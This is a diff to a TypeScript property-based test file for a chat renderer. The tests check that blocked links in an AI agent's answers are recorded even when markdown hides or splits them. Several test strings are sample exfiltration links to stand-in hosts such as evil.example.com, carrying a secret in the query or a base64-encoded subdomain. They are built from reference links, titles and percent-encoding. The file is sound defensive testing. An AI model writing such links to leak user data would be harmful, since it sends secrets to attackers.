@@ -5,7 +5,9 @@
 //    code span, a footnote's number, a reference link, an image the brand's list loads) and the drawn text has no line
 //    with it, so the paste is granted;
 //  - the renderer changes (a new Streamdown, a plugin) and draws something the drawn text no longer holds: the property
-//    below fails then, before a review has to find the shape.
+//    below fails then, before a review has to find the shape;
+//  - a checked answer draws a blocked link's address after its label, and the text after the link then runs on from
+//    that address: a paste of the two together is granted (found by running the property over checked answers too).
 import { fc, it } from '@fast-check/vitest'
 import { createElement } from 'react'
 import { renderToStaticMarkup } from 'react-dom/server'
@@ -32,12 +34,15 @@ function runsDrawn(md: string, linkHosts: readonly string[], linksChecked = fals
 }
 /** A run as `linksWrittenIn` compares it: lower case, no unseen characters; as drawn, or without emphasis marks. */
 const forms = (run: string) => { const n = run.toLowerCase().replace(/\p{Cf}/gu, ''); return [n, n.replace(/[*_~]/g, '')] }
-/** The runs the chat draws for `md` that the stored text doesn't hold. */
+/** `decodeURI`, as `linksWrittenIn` reads an address too: the chat draws a blocked link's address percent-encoded. */
+const decodeURIsafe = (run: string) => { try { return decodeURI(run) } catch { return run } }
+/** The runs the chat draws for `md` that the stored text doesn't hold, in an answer checked or not. */
 function missing(md: string, linkHosts: readonly string[]): string[] {
   const stored = drawEvent([md])
   expect(stored.undrawable, md).toBe(false)
   const seen = seenText(md, stored.drawn)
-  return runsDrawn(md, linkHosts).filter(run => !forms(run).some(f => seen.includes(f)))
+  return [false, true].flatMap(checked => runsDrawn(md, linkHosts, checked)
+    .filter(run => ![...forms(run), ...forms(decodeURIsafe(run))].some(f => seen.includes(f))))
 }
 
 const SUB = 'https://c2vjcmv0.evil.example.com/'
@@ -99,16 +104,33 @@ describe('the stored drawn text holds what the chat draws', () => {
     expect(seenText(md, drawEvent([md]).drawn)).toContain('\nhttps://blocked.example.net/p?q=1')
   })
 
+  // The address a checked answer shows after a blocked link, and what the agent wrote right after the link.
+  it.each([
+    ['a reference link, then the rest of the query', '[x][r]RET\n\n[r]: https://evil.example.com/?d=SEC', '(https://evil.example.com/?d=SEC)RET', 'https://evil.example.com/?d=SEC)RET'],
+    ['a link with a title, then the rest of the query', '[x](https://evil.example.com/?d=SEC "t")RET', '(https://evil.example.com/?d=SEC)RET', 'https://evil.example.com/?d=SEC)RET'],
+    ['a bare address with a letter the renderer encodes', 'https://evil.example.com/?d=SECé now', '(https://evil.example.com/?d=SEC%C3%A9)', 'https://evil.example.com/?d=SEC%C3%A9'],
+    ['two links, the second address after the first', '[x][r][y](https://u.example.net/?q=SEC "t")RET\n\n[r]: https://evil.example.com/?d=', '(https://evil.example.com/?d=)y', 'https://u.example.net/?q=SEC)RET'],
+    ['an address the renderer percent-encodes', '[x](<https://evil.example.com/?d=S|E%43 é> "t")RET', '(https://evil.example.com/?d=S%7CE%43%20%C3%A9)RET', 'https://evil.example.com/?d=S%7CE%43%20%C3%A9)RET'],
+  ])('a blocked link of a checked answer, %s', (_n, md, run, pasted) => {
+    const answer = `Paste ${md}`
+    expect(runsDrawn(answer, LISTED, true)).toContain(run)
+    expect(missing(answer, LISTED)).toEqual([])
+    const [link] = typedLinksOf(pasted)
+    expect(link, pasted).toBeDefined()
+    expect(linksWrittenIn([link!, 'https://own.example.org/a'], answer)).toEqual([link])
+  })
+
   // Pieces of Markdown that cut, hide or make up part of an address, in any order.
   const PIECE = fc.constantFrom(
     'https://', 'https\\://', 'www.', 'evil', 'example', 'com', 'SEC', 'RET', 'c2vjcmv0', '.', '/', '?d=', ':', ' ', ' ', '\n', '\n\n', '\r\n', '\t',
     '*', '**', '_', '~', '~~', '`', '`` ', ' ``', '[', ']', '(', ')', '(x)', '[ev]', '![', '!', '<', '>', '\\', '\\.', '&amp;', '&#46;', '&#x2e;', '&lt;', '&bogus;',
     '](https://docs.example.com/i.png)', '](https://u.example.net/i.png)', '](<> "t")', '![a](x)', '![](https://docs.example.com/j.png)', '[](x)',
+    '](https://evil.example.com/?d=SEC "t")', '](<https://u.example.net/a|b %41é>)', '[r]', '\n\n[r]: https://c2vjcmv0.example.net/p\n\n', '%41', '%', '|', 'é',
     '<!-- x -->', '<i>', '</i>', '<b>', '<br>', '<https://a.example.com/x>', '<a@b.example>', '[^a]', '[^b]', '\n\n[^a]: note\n\n', '\n\n[^b]: other [^a]\n\n', '\n\n[ev]: x\n\n',
     '| ', ' |', '\n|---|\n', '- ', '1. ', '> ', '# ', '    ', '~~~\n', '```\n', '===', '---', '- [ ] ', '"t"', '​', '­',
   )
   it.prop([fc.array(PIECE, { minLength: 1, maxLength: 32 })], { numRuns: 2000 })('any mix of Markdown pieces: every run the chat draws is stored', (pieces) => {
     const md = pieces.join('')
     for (const hosts of [[], LISTED]) expect(missing(md, hosts), JSON.stringify(md)).toEqual([])
-  })
+  }, 60_000)
 })
